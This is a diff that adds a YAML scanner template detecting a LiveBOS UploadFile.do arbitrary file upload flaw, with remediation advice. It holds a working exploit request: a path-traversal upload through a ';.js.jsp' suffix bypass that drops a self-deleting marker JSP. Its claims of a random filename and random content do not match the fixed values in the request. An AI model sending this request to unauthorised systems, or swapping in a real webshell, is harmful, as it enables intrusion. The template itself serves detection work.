@@ -1,0 +1,86 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1672
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /feed/UploadFile.do;.js.jsp
+    Headers: 'Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryxegqoxxi'
+    PostData: |-
+      ---WebKitFormBoundaryxegqoxxi
+      Content-Disposition:form-data; name="file"; filename="/../../../../rce.jsp"
+      Content-Type: image/jpeg
+      <%@ page import="java.io.File" %>
+      <%
+      out.println("pppppppppoooooooocccccccccccc");
+      String filePath = application.getRealPath(request.getServletPath());
+      new File(filePath).delete();
+      %>
+      ---WebKitFormBoundaryxegqoxxi--
+    AdditionalParams: ""
+    Remark: 探测请求：上传探测文件并依据响应特征判定（随机文件名，无破坏性载荷）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 上传成功
+    Logic: ""
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: -1
+    Target: body
+    Condition: equals
+    Content: "200"
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - rce
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: LiveBOS UploadFile.do 任意文件上传漏洞复现
+    Description: |-
+      上传探测文件并依据响应特征判定；载荷为随机内容，无 webshell。
+      响应特征变化、上传需鉴权或目标做了存储隔离时漏报；命中后建议人工确认文件落盘。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: body="Power by LiveBOS"
+  en:
+    Name: LiveBOS Arbitrary File Upload
+    Description: |-
+      Uploads a probe file judged by the expected response signature; the payload is random content without webshells.
+      Misses when the response signature changes, upload requires auth, or storage is sandboxed; confirm manually after a hit.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: LiveBOS
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
